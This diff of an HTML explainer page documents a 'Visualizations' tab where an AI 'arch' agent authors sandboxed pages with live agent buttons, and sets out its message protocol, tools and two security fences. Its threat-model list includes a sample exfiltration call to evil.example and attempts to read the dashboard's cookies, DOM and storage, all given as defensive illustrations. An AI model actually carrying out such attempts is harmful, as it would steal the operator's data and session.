@@ -3,166 +3,171 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Honest delivery — what "sent" means now</title>
-<style>
-  :root { --bg:#faf8f4; --fg:#2b2b29; --mut:#6b6b66; --acc:#c96442; --bd:#e4ddd2; --card:#fff; --ok:#2f8a55; --bad:#d64545; --warn:#d9822b; --wait:#c9a227; }
-  @media (prefers-color-scheme: dark) { :root { --bg:#1b1e25; --fg:#e8e8e6; --mut:#a9b0bb; --acc:#e08a6a; --bd:#3a3f4a; --card:#232733; } }
-  * { box-sizing: border-box; }
-  body { margin:0; font:15px/1.5 system-ui, sans-serif; background:var(--bg); color:var(--fg); }
-  header { padding:18px 24px 4px; } h1 { margin:0; font-size:22px; } .sub { color:var(--mut); }
-  nav { display:flex; gap:6px; padding:10px 24px; flex-wrap:wrap; border-bottom:1px solid var(--bd); }
-  nav button, .btn { font:inherit; background:transparent; border:1px solid var(--bd); color:var(--fg); border-radius:999px; padding:5px 14px; cursor:pointer; }
-  nav button[aria-pressed="true"], .btn.on { border-color:var(--acc); background:color-mix(in srgb, var(--acc) 14%, transparent); font-weight:600; }
-  .btn:disabled { opacity:.4; cursor:default; }
-  main { padding:16px 24px 48px; max-width:1180px; }
-  section { display:none; } section.on { display:block; }
-  .card { background:var(--card); border:1px solid var(--bd); border-radius:12px; padding:16px 18px; margin:12px 0; }
-  .tldr { font-size:17px; }
-  .tldr b { color:var(--acc); }
-
-  /* the flow diagram */
-  .flow { display:grid; grid-template-columns: repeat(4, 1fr); gap:14px; align-items:stretch; margin:14px 0 8px; }
-  .node { border:2px solid var(--bd); border-radius:12px; padding:10px 12px; background:var(--card); transition: all .35s; min-height:118px; position:relative; }
-  .node h4 { margin:0 0 4px; font-size:14px; }
-  .node .who { font-size:12px; color:var(--mut); }
-  .node .say { margin-top:6px; font-size:13.5px; min-height:40px; }
-  .node.lit { border-color:var(--acc); box-shadow:0 0 0 4px color-mix(in srgb, var(--acc) 18%, transparent); }
-  .node.good { border-color:var(--ok); box-shadow:0 0 0 4px color-mix(in srgb, var(--ok) 18%, transparent); }
-  .node.bad { border-color:var(--bad); box-shadow:0 0 0 4px color-mix(in srgb, var(--bad) 18%, transparent); }
-  .conv { display:flex; gap:6px; margin-top:6px; flex-wrap:wrap; }
-  .conv span { font:12px ui-monospace, monospace; padding:2px 7px; border-radius:6px; border:1px dashed var(--bd); }
-  .conv span.live { border-style:solid; border-color:var(--ok); color:var(--ok); }
-  .conv span.dead { text-decoration:line-through; color:var(--bad); border-color:var(--bad); }
-  .conv span.pick { background:color-mix(in srgb, var(--acc) 18%, transparent); border-color:var(--acc); font-weight:700; }
-  .verdict { margin:10px 0 4px; padding:10px 12px; border-radius:10px; font-weight:600; display:none; }
-  .verdict.show { display:block; }
-  .verdict.bad { background:color-mix(in srgb, var(--bad) 12%, transparent); color:var(--bad); }
-  .verdict.good { background:color-mix(in srgb, var(--ok) 12%, transparent); color:var(--ok); }
-  .stepbar { display:flex; gap:8px; align-items:center; flex-wrap:wrap; }
-  .stepno { color:var(--mut); font-size:13px; }
-  .lie { display:inline-block; padding:1px 8px; border-radius:999px; background:var(--bad); color:#fff; font-size:12px; font-weight:700; margin-left:6px; }
-
-  /* outcomes simulator */
-  .sit { display:flex; flex-wrap:wrap; gap:6px; margin:8px 0 12px; }
-  .grid2 { display:grid; grid-template-columns: 1fr 1fr; gap:14px; }
-  .pill { display:inline-block; padding:2px 10px; border-radius:999px; font-weight:700; font-size:13px; }
-  .pill.ok { background:var(--ok); color:#fff; } .pill.bad { background:var(--bad); color:#fff; } .pill.warn { background:var(--warn); color:#fff; }
-  .row { display:grid; grid-template-columns: 46px 130px 120px 1fr; gap:8px; font-size:13px; padding:3px 0; border-bottom:1px solid var(--bd); }
-  .row .ok { color:var(--ok); font-weight:700; } .row .bad { color:var(--bad); font-weight:700; } .row .m { color:var(--mut); }
-  table { border-collapse:collapse; width:100%; font-size:14px; }
-  td, th { border-bottom:1px solid var(--bd); padding:7px 8px; text-align:left; vertical-align:top; }
-  th { color:var(--mut); font-weight:600; }
-  code { font-size:12.5px; background:color-mix(in srgb, var(--acc) 10%, transparent); padding:0 4px; border-radius:4px; }
-  img.shot { width:100%; border:1px solid var(--bd); border-radius:10px; }
-  @media (max-width: 860px) { .flow { grid-template-columns: 1fr 1fr; } .grid2 { grid-template-columns: 1fr; } }
-</style>
+<title>Visualizations tab — arch-drawn pictures with live agent buttons</title>
+<link rel="stylesheet" href="./app.css">
 </head>
 <body>
 <header>
-  <h1>📨 Honest delivery — when the arch says "sent", it really arrived</h1>
-  <div class="sub">PR #196 · the bug behind goal 64b88053: the arch "sent" messages to web-flow-autodev#2 that never arrived</div>
+  <h1>Visualizations: the arch draws, the buttons are live</h1>
+  <div class="sub">Fleet task 91029ef0 · openspec <code>visualizations-tab</code> · what was built, how a page talks to the dashboard, and why it cannot do anything else</div>
 </header>
 <nav id="nav">
-  <button data-s="short" aria-pressed="true">In one minute</button>
-  <button data-s="flow">Watch it: before vs after</button>
-  <button data-s="sim">Every outcome</button>
-  <button data-s="see">Where you see it</button>
-  <button data-s="proof">The evidence</button>
+  <button data-view="picture" aria-pressed="true">1 · The picture</button>
+  <button data-view="protocol">2 · How a button comes alive</button>
+  <button data-view="safety">3 · What the page cannot do</button>
+  <button data-view="arch">4 · How the arch draws</button>
+  <button data-view="try">5 · Try the states</button>
 </nav>
 <main>
-
-<section id="short" class="on">
-  <div class="card tldr">
-    <p>Every repo agent has <b>conversations</b>. Your dock shows one of them. The harness also kept an old note: <i>"this agent's main conversation is X"</i>.</p>
-    <p>For web-flow-autodev#2 that note was from <b>18 October</b> and pointed at a conversation that <b>no longer exists</b>. Claude Code deletes old conversations. The arch sent to that dead conversation, so Claude refused at once. But the harness <b>had already told the arch "sent"</b>.</p>
-    <p>So the arch believed it, told you so, and every time it looked at the agent's conversation it saw <b>"0 messages"</b>.</p>
-  </div>
-  <div class="card">
-    <table>
-      <tr><th></th><th>Before</th><th>After this fix</th></tr>
-      <tr><td><b>Where a message goes</b></td><td>the old note (a dead conversation)</td><td>the conversation <b>your dock shows</b></td></tr>
-      <tr><td><b>When it says "sent"</b></td><td>the moment it <i>started trying</i></td><td>only once the message is <b>in that conversation</b>, with proof (conversation + message number)</td></tr>
-      <tr><td><b>When it fails</b></td><td>still "sent"</td><td>it says so and why: <code>undelivered</code>, <code>no-session</code>, <code>unconfirmed</code></td></tr>
-      <tr><td><b>Reading the agent</b></td><td>"0 messages" even when it can't read</td><td>real messages, or an honest "couldn't read"</td></tr>
-      <tr><td><b>The old note</b></td><td>stuck forever</td><td>fixes itself when its conversation is gone</td></tr>
-      <tr><td><b>You</b></td><td>can't tell what landed</td><td>Subagents → goal → <b>"Sends — 1 of 5 landed"</b></td></tr>
-    </table>
-  </div>
-</section>
-
-<section id="flow">
-  <div class="card">
-    <div class="stepbar">
-      <button class="btn on" id="m-before">❌ Before</button>
-      <button class="btn" id="m-after">✅ After</button>
-      <span style="flex:1"></span>
-      <button class="btn" id="prev">◀</button>
-      <button class="btn" id="next">Next step ▶</button>
-      <button class="btn" id="play">▶ Play</button>
-      <span class="stepno" id="stepno"></span>
-    </div>
-    <div class="flow">
-      <div class="node" id="n-arch"><h4>🏛 Arch (goal)</h4><div class="who">wants to tell the agent something</div><div class="say" id="s-arch"></div></div>
-      <div class="node" id="n-harness"><h4>⚙️ Harness</h4><div class="who">picks which conversation to send to</div><div class="say" id="s-harness"></div>
-        <div class="conv"><span id="c-old">5acfe5fd · old note</span><span id="c-dock">81439bee · your dock</span></div></div>
-      <div class="node" id="n-claude"><h4>🤖 Claude (the agent)</h4><div class="who">continues that conversation</div><div class="say" id="s-claude"></div></div>
-      <div class="node" id="n-dock"><h4>👀 Your dock</h4><div class="who">what you see</div><div class="say" id="s-dock"></div></div>
-    </div>
-    <div class="verdict" id="verdict"></div>
-  </div>
-</section>
-
-<section id="sim">
-  <div class="card">
-    <div class="sub">Pick a situation. You see what the arch is told now, and the row it adds to the goal's Sends list.</div>
-    <div class="sit" id="sit"></div>
+  <section id="picture" class="on">
+    <div class="card tldr">Before: the Kanban, the Task graph and Fleet Status each show the fleet from <b>one fixed angle</b>. After: the Management dashboard has a <b>Visualizations</b> tab — free-form HTML/SVG/JS pages the <b>arch authors</b>, stored on the hub, where <code>&lt;repo-agent handle="MACHINE/repo#n"&gt;</code> becomes the <b>same agent button a Kanban leg shows</b>, kept live, and a <b>double-click opens the agent</b> — on any machine.</div>
     <div class="grid2">
-      <div>
-        <h4 style="margin:4px 0">What the arch is told</h4>
-        <div id="sim-status" style="margin:6px 0"></div>
-        <div id="sim-detail" class="sub"></div>
-        <h4 style="margin:14px 0 4px">Before this fix it would have said</h4>
-        <div id="sim-before"></div>
+      <div class="card">
+        <h3>The tab</h3>
+        <div class="mock">
+          <div class="mock-rail">
+            <div class="mock-rail-h"><b>🖼 Visualizations</b><span class="pill">+ New</span></div>
+            <div class="mock-item on"><b>Bironext local effort</b><span class="dim">edited 2 min ago · 9 agents · 3 cards</span></div>
+            <div class="mock-item"><b>Who talks to whom</b><span class="dim">edited yesterday · 4 agents</span></div>
+            <div class="dim small">rename · source · delete under each item</div>
+          </div>
+          <div class="mock-main">
+            <div class="mock-bar"><b>Bironext local effort</b><span class="dim">9 agent buttons · 3 card chips · 9 unknown</span><span class="pill">↻ reload</span></div>
+            <div class="mock-frame">
+              <div class="lane"><h4>DESKTOP-POAPPP3 <span class="dim">development</span></h4><span class="vb live"><i class="dot run"></i><b>web-flow-autodev#2</b><span class="m">· DESKTOP-POAPPP3 · ⎇ bironext-local · running</span></span><span class="vb live" style="--mh:140"><i class="dot"></i><b>prgcopies</b><span class="m">· ⎇ main · available</span></span></div>
+              <div class="lane"><h4>laptop_pisarna <span class="dim">idle second seat</span></h4><span class="vb dead"><i class="dot dead"></i><b>✖ unknown agent</b><span class="m">· laptop_pisarna/prg</span></span></div>
+              <div class="lane"><h4>Cards</h4><span class="vc"><span class="col">Committed</span><b>bironext local installer work</b><span class="m">· #f743bdac</span></span></div>
+            </div>
+            <div class="dim small">the right pane is an <code>&lt;iframe sandbox="allow-scripts"&gt;</code> showing <code>GET /api/visualizations/{id}/page</code></div>
+          </div>
+        </div>
       </div>
-      <div>
-        <h4 style="margin:4px 0">Subagents → goal → Sends</h4>
-        <div id="sim-list"></div>
+      <div class="card">
+        <h3>What is where</h3>
+        <ul class="facts">
+          <li><b>Store</b> — <code>%APPDATA%\ClaudeWeb\visualizations.json</code>, the same family as <code>elaborate-ideas.json</code>. Records: id, title, content (the raw HTML), created, updated. Seeded once with the Bironext demo; a deleted demo stays deleted.</li>
+          <li><b>API</b> — <code>/api/visualizations</code> list · create · read · update · delete, plus <code>/{id}/page</code>: the content with the harness's embed runtime injected, served no-store.</li>
+          <li><b>Tab</b> — <code>client/src/manage/VisualizationsTab.jsx</code>: the list rail, the sandboxed iframe, and the bridge that answers the page from the fleet status it polls.</li>
+          <li><b>Arch tools</b> — <code>list_visualizations</code>, <code>read_visualization</code>, <code>write_visualization</code>, <code>delete_visualization</code>; the role prompt (v26) teaches the embed.</li>
+          <li><b>Kanban / Understanding</b> — unchanged, except a passive "highlight this card" listener on the Kanban for the card chips.</li>
+        </ul>
       </div>
     </div>
-  </div>
-</section>
+  </section>
 
-<section id="see">
-  <div class="card">
-    <p><b>Management → Subagents → a goal → Step plan.</b> Under the plan there is a <b>Sends</b> list: every message the goal tried to send, newest first. ✓ green = it landed (with the conversation and message number); ✗ red = it did not, with the reason.</p>
-    <img class="shot" src="./img/sends.png" alt="The Sends list under a goal in the Subagents tab">
-    <p class="sub">From the test run on a throwaway agent: 1 of 5 landed. The other four are the four ways a send can now fail honestly.</p>
-  </div>
-</section>
+  <section id="protocol">
+    <div class="card tldr">A page runs in an <b>opaque origin</b>: it cannot read the fleet itself. So it <b>asks</b> the tab for its handles over <code>postMessage</code>, the tab <b>answers</b> from the fleet status it already polls, and re-answers every 5 s so the dot and branch stay live. Press <b>Play</b>.</div>
+    <div class="card">
+      <div class="flow" id="flow">
+        <div class="node" id="n-page"><h4>The page</h4><div class="who">sandboxed iframe · opaque origin</div><div class="say" id="s-page">loads; the injected runtime scans for <code>&lt;repo-agent&gt;</code> and <code>&lt;board-card&gt;</code></div></div>
+        <div class="arrow" id="a1">→</div>
+        <div class="node" id="n-tab"><h4>The tab</h4><div class="who">VisualizationsTab.jsx · vizBridge.js</div><div class="say" id="s-tab">waiting</div></div>
+        <div class="arrow" id="a2">→</div>
+        <div class="node" id="n-fleet"><h4>Fleet status + board</h4><div class="who">GET /api/arch/fleet/status · /api/taskgraph</div><div class="say" id="s-fleet">polled every 5 s / 15 s</div></div>
+        <div class="arrow" id="a3">→</div>
+        <div class="node" id="n-open"><h4>The opener</h4><div class="who">openAgentHarness — the Kanban legs' call</div><div class="say" id="s-open">idle</div></div>
+      </div>
+      <div class="steps" id="steps"></div>
+      <div class="row"><button class="btn" id="play">▶ Play</button><button class="btn" id="step">Step</button><button class="btn" id="reset">Reset</button></div>
+    </div>
+    <div class="card">
+      <h3>The three messages — and nothing else</h3>
+      <table class="t">
+        <tr><th>Direction</th><th>Type</th><th>Payload</th><th>When</th></tr>
+        <tr><td>page → tab</td><td><code>viz:resolve</code></td><td><code>{ handles: [...], cards: [...] }</code></td><td>on load, and when the page adds elements (MutationObserver)</td></tr>
+        <tr><td>tab → page</td><td><code>viz:state</code></td><td><code>{ agents: { handle: row | null }, cards: { ref: row | null } }</code></td><td>the answer, and again on every fleet poll</td></tr>
+        <tr><td>page → tab</td><td><code>viz:open-agent</code></td><td><code>{ handle }</code></td><td>double-click on a live button</td></tr>
+        <tr><td>page → tab</td><td><code>viz:open-card</code></td><td><code>{ id }</code></td><td>click on a card chip</td></tr>
+      </table>
+      <p class="dim">The tab accepts a message only from <b>its own iframe's window</b>; the page accepts <code>viz:state</code> only from <code>window.parent</code>. <code>null</code> in the answer is the dead state — never a guess.</p>
+    </div>
+  </section>
 
-<section id="proof">
-  <div class="card">
-    <h3 style="margin-top:0">What I found on this machine (read-only; the agent wasn't touched)</h3>
-    <table>
-      <tr><th>Record for web-flow-autodev#2</th><th>Value</th></tr>
-      <tr><td>Conversation in your dock</td><td><code>81439bee…</code>, 110 MB, written today</td></tr>
-      <tr><td>The old "main conversation" note</td><td><code>5acfe5fd…</code>, set 18 Oct, never updated</td></tr>
-      <tr><td>Does <code>5acfe5fd</code> exist on disk?</td><td><b style="color:var(--bad)">No, nowhere</b></td></tr>
-      <tr><td>The arch's 7 messages in the agent's conversations?</td><td><b style="color:var(--bad)">0 found</b></td></tr>
-      <tr><td>Harness log at each send</td><td><code>arch -&gt; "web-flow-autodev" (session 5acfe5fd…)</code><br><code>ERROR: Run failed: The source conversation is missing…</code> (same second)</td></tr>
-    </table>
-    <h3>How it was tested (isolated copy, throwaway agent, real Claude turns)</h3>
-    <table>
-      <tr><th>Case</th><th>Result</th></tr>
-      <tr><td>Old note dead, dock on a live conversation (this bug)</td><td><span class="pill ok">sent</span> into the dock's conversation, message #2, confirmed in the file; note corrected</td></tr>
-      <tr><td>No usable conversation at all</td><td><span class="pill bad">no-session</span>, nothing started</td></tr>
-      <tr><td>Claude can't start (login expired)</td><td><span class="pill bad">undelivered</span> + the error</td></tr>
-      <tr><td>Claude hangs</td><td><span class="pill warn">unconfirmed</span>, then <span class="pill warn">busy</span></td></tr>
-    </table>
-    <p class="sub">15/15 checks · 1117 .NET + 380 client tests · not merged, not deployed. After deploy, web-flow-autodev#2's old note corrects itself to <code>81439bee</code> on the first start.</p>
-  </div>
-</section>
+  <section id="safety">
+    <div class="card tldr">The brief's rule: <b>an authored page cannot reach harness APIs beyond the documented embed</b>. It is enforced <b>twice</b>, by two independent mechanisms — toggle them below to see what each one alone would leave open.</div>
+    <div class="grid2">
+      <div class="card">
+        <h3>Two fences</h3>
+        <label class="sw"><input type="checkbox" id="f-sandbox" checked> <b>Fence 1 · sandbox="allow-scripts"</b> (never <code>allow-same-origin</code>)</label>
+        <p class="dim">The page runs in an <b>opaque origin</b>: no cookies, no access to the dashboard's DOM or storage, and a <code>fetch('/api/…')</code> is a cross-origin request without credentials — the password gate refuses it.</p>
+        <label class="sw"><input type="checkbox" id="f-csp" checked> <b>Fence 2 · Content-Security-Policy on the page</b></label>
+        <pre class="code">default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline';
+img-src data: blob:; font-src data:; connect-src 'none';
+frame-ancestors 'self'; form-action 'none'</pre>
+        <p class="dim">No network at all (<code>connect-src 'none'</code>), no external scripts or stylesheets (inline only), framed only by this origin.</p>
+      </div>
+      <div class="card">
+        <h3>What a hostile page could try</h3>
+        <ul class="attempts" id="attempts">
+          <li data-needs="csp sandbox"><code>fetch('/api/repos')</code> with the Operator's cookie</li>
+          <li data-needs="csp sandbox"><code>fetch('https://evil.example', { body: … })</code> — exfiltrate</li>
+          <li data-needs="csp"><code>&lt;script src="https://cdn…"&gt;</code> — load outside code</li>
+          <li data-needs="sandbox"><code>window.parent.document</code> — read the dashboard</li>
+          <li data-needs="sandbox"><code>localStorage</code> of the dashboard</li>
+          <li data-needs="sandbox"><code>window.top.location = …</code> — navigate the dashboard away</li>
+          <li data-needs="none"><code>parent.postMessage({ type: 'viz:resolve', … })</code> — allowed: that is the embed</li>
+        </ul>
+        <p class="dim">A line turns red when the fences you left on no longer stop it. With both on, only the embed's own messages get through — and the tab acts on exactly three of them.</p>
+      </div>
+    </div>
+  </section>
 
+  <section id="arch">
+    <div class="card tldr">The arch has <b>no hands</b> — except here. <code>write_visualization</code> is the one dashboard surface it writes. Its role prompt (v26) teaches the embed and the sandbox rule, so when the Operator asks for a picture the arch draws one the Operator can click.</div>
+    <div class="grid2">
+      <div class="card">
+        <h3>The tools</h3>
+        <table class="t">
+          <tr><th>Tool</th><th>Does</th></tr>
+          <tr><td><code>list_visualizations</code></td><td>index: id, title, timestamps, size, embed counts</td></tr>
+          <tr><td><code>read_visualization</code></td><td>one page in full, by id or exact title — read before updating in place</td></tr>
+          <tr><td><code>write_visualization</code></td><td>no id → create (title + content); id → update title and/or content</td></tr>
+          <tr><td><code>delete_visualization</code></td><td>by id; only on the Operator's ask or for a superseded page of its own</td></tr>
+        </table>
+        <p class="dim">Every call is audited like every other arch tool. The arch is told: check handles against <code>list_agents</code> first — a wrong one renders dead.</p>
+      </div>
+      <div class="card">
+        <h3>The example the role prompt carries</h3>
+        <pre class="code">&lt;h2&gt;Bironext local&lt;/h2&gt;
+&lt;section class="lane"&gt;&lt;h3&gt;DESKTOP-POAPPP3 · development&lt;/h3&gt;
+  &lt;repo-agent handle="DESKTOP-POAPPP3/web-flow-autodev#2"&gt;&lt;/repo-agent&gt;
+  &lt;repo-agent handle="DESKTOP-POAPPP3/prgcopies"&gt;&lt;/repo-agent&gt;&lt;/section&gt;
+&lt;p&gt;Cards: &lt;board-card card="f743bdac"&gt;&lt;/board-card&gt;&lt;/p&gt;</pre>
+        <p class="dim">A fragment like this is wrapped into a full document by the harness; a full document gets the runtime injected before <code>&lt;/head&gt;</code>. Nothing else in the authored markup is touched.</p>
+      </div>
+    </div>
+    <div class="card">
+      <h3>Graphs: Cytoscape.js, vendored and inlined</h3>
+      <p>The page's CSP forbids external scripts, so a library is never fetched: Cytoscape.js (3.34.0) is embedded in the harness and <b>inlined into any page that mentions <code>cytoscape</code></b>, before the author's script. Graph nodes are canvas, not DOM, so the runtime offers <code>vizEmbed</code>: <code>watch(handles)</code> asks for handles with no tag, <code>onState(fn)</code> fires with the resolved rows on every fleet update (colour the node by <code>availability</code>; <code>null</code> = unknown = dead), and <code>openAgent(handle)</code> on a node's <code>dbltap</code> opens the agent exactly like a button's double-click.</p>
+    </div>
+    <div class="card">
+      <h3>The seeded demo</h3>
+      <p>Three lanes — <b>DESKTOP-POAPPP3</b> (development: web-flow-autodev#2, prgcopies, agent-vm-spawn), <b>laptop_pisarna</b> (idle second seat), <b>fotrsqlbirokrat</b> (deployment target) — arrows "web-flow-autodev orchestrates prg" and "agent-vm-spawn runs the VM install tests", and the cards f743bdac / 4202fce6 / 8e3ff4e1. On a harness whose fleet does not list those handles every button is dead — which is the <b>honest</b> state, and shows an author exactly what a wrong handle looks like.</p>
+    </div>
+  </section>
+
+  <section id="try">
+    <div class="card tldr">The same button, four states. Hover for the title text the real button carries; double-click a live one to see what the page sends.</div>
+    <div class="card">
+      <div class="states">
+        <div><div class="dim small">resolving (before the tab answers)</div><span class="vb pending"><i class="dot"></i><b>DESKTOP-POAPPP3/prgcopies</b></span></div>
+        <div><div class="dim small">idle · available</div><span class="vb live" style="--mh:28;--rh:140" title="DESKTOP-POAPPP3/prgcopies · on main · available · double-click: open this agent"><i class="dot"></i><b>prgcopies</b><span class="m">· DESKTOP-POAPPP3 · ⎇ main · available</span></span></div>
+        <div><div class="dim small">running</div><span class="vb live run" style="--mh:212;--rh:282" title="DESKTOP-POAPPP3/web-flow-autodev#2 · on bironext-local · running · double-click: open this agent"><i class="dot run"></i><b>web-flow-autodev#2</b><span class="m">· DESKTOP-POAPPP3 · ⎇ bironext-local · running</span></span></div>
+        <div><div class="dim small">dead — no fleet machine lists the handle</div><span class="vb dead" title='unknown agent: no fleet machine lists "laptop_pisarna/prg"'><i class="dot dead"></i><b>✖ unknown agent</b><span class="m">· laptop_pisarna/prg</span></span></div>
+      </div>
+      <div class="row"><span class="dim" id="sent">double-click a live button above…</span></div>
+    </div>
+    <div class="card">
+      <h3>What the E2E proved on an isolated harness</h3>
+      <ul class="facts">
+        <li>the arch created a visualization with <code>write_visualization</code> in a real turn; the tab listed it next to the demo;</li>
+        <li>the demo rendered its hub handles dead on this fleet, marked <b>✖ unknown agent</b>;</li>
+        <li>a live button showed name · machine · branch · availability, and a <b>double-click opened the agent's harness tab</b> at its dock deep link;</li>
+        <li><code>fetch('/api/repos')</code> from inside the page was blocked; the page answered with <code>connect-src 'none'</code> and <code>no-store</code>;</li>
+        <li>a reload still listed and rendered it; rename and delete worked.</li>
+      </ul>
+    </div>
+  </section>
 </main>
 <script src="./app.js"></script>
 </body>
